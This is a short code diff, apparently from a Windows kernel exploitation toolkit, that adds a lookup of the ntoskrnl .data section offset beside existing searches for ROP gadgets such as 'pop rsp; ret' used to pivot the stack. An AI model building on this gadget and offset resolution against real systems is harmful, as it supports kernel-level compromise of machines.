@@ -65,6 +65,9 @@ bool Kit::initoffset(char option) {
         ImageMapping img{};
         if (!MapImageFile(kDefaultNtosPath, img)) return false;
 
+        offsets.NTOSKRNLdata = GetSectionRva(img, ".data");
+        printf(".data section offset found at: %llx\n", offsets.NTOSKRNLdata);
+
         GetGadget("jmp rax", offsets.GADGET_jmp_rax, false);
         GetGadget("pop rsp; ret", offsets.GADGET_pop_rsp_ret, false);
         UnmapImageFile(img);
